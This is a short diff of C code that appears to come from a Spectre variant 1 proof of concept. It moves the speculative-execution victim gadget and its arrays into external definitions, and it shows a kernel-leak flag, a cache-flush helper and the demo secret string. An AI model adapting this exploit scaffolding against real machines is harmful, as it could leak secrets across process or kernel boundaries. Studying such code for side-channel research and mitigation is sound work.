@@ -30,11 +30,15 @@ Victim code.
 #define SECRET_OFFSET (ARRAY2_SIZE + ARRAY2_OFFSET + 4096)
 #define FILE_SIZE_USER (SECRET_OFFSET + 4096)
 
+static int leak_kernel = 0;
+static int f_secret, f_gadget, f_spectre;
+
 static uint8_t *file_map;
-static uint32_t *array1_size;
+extern uint8_t *array1;
+extern uint8_t *array2;
+extern uint32_t *array1_size;
+
 static unsigned long *offset;
-static uint8_t *array1;
-static uint8_t *array2;
 static char *secret;
 
 static const uint8_t array1_rom[160] = {
@@ -59,17 +63,7 @@ static const uint8_t array1_rom[160] = {
 static const char secret_rom[] = "The Magic Words are Squeamish Ossifrage.";
 
 
-uint8_t temp = 0; /* Used so compiler won’t optimize out victim_function() */
-int leak_kernel = 0;
-int f_secret, f_gadget, f_spectre;
-
-#pragma GCC push_options
-#pragma GCC optimize ("O2")
-void victim_function(size_t x) {
-  if (x < *array1_size) {
-    temp &= array2[array1[x] * ARRAY2_CHAR_SIZE];
-  }
-}
+extern void victim_function(size_t x);
 
 void victim_function_wrapper(size_t x)
 {
@@ -92,7 +86,6 @@ void victim_function_wrapper(size_t x)
         victim_function(x);
     }
 }
-#pragma GCC pop_options
 
 #ifdef __x86_64__
 static inline void flush(void *addr) {
